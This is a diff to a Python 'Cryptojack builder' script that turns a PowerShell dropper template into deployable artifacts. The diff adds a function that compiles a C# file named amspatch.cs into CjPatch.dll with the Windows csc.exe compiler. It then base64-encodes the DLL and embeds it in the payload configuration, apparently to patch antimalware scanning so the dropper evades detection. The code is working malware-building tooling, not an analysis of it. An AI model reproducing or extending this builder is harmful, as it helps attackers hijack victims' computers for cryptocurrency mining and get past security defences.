@@ -1,10 +1,12 @@
 #!/usr/bin/env python3
 """Cryptojack builder - compiles payload/dropper.ps1 into deployable artifacts."""
-import argparse, base64, json, os, random, string, sys
+import argparse, base64, json, os, random, string, subprocess, sys
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 TPL  = os.path.join(HERE, 'payload', 'dropper.ps1')
 OUT  = os.path.join(HERE, 'build')
+BUILD   = OUT
+PAYLOAD = os.path.join(HERE, 'payload')
 
 def b64(s): return base64.b64encode(s.encode('utf-8')).decode('ascii')
 
@@ -36,6 +38,33 @@ def build_cfg(a):
     else:
         cfg['activeFrom'], cfg['activeTo'] = -1, -1
     return cfg
+
+
+def build_patch_asm():
+    """Compile payload/amspatch.cs -> bytes. Returns base64 or '' ."""
+    cs = os.path.join(PAYLOAD, 'amspatch.cs')
+    if not os.path.exists(cs):
+        return ''
+    out = os.path.join(BUILD, 'CjPatch.dll')
+    if os.path.exists(out):
+        try: os.remove(out)
+        except Exception: pass
+    cc = r'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
+    if not os.path.exists(cc):
+        cc = r'C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe'
+    try:
+        r = subprocess.run([cc, '/target:library', '/platform:x64', '/optimize+', '/nologo',
+                            '/out:' + out, cs], capture_output=True, text=True, timeout=180)
+        if r.returncode != 0 or not os.path.exists(out):
+            print('  asm compile failed: ' + (r.stdout + r.stderr)[-300:])
+            return ''
+        raw = open(out, 'rb').read()
+        print('  asm: CjPatch.dll %d bytes' % len(raw))
+        return base64.b64encode(raw).decode()
+    except Exception as e:
+        print('  asm error: %s' % e)
+        return ''
+
 
 def render(cfg, seed=None):
     tpl = open(TPL, encoding='utf-8').read()
@@ -233,6 +262,8 @@ def main():
     a = ap.parse_args()
 
     cfg  = build_cfg(a)
+    asm  = build_patch_asm()
+    if asm: cfg['asmB64'] = asm
     poly = render(cfg, a.seed)
     os.makedirs(OUT, exist_ok=True)
 
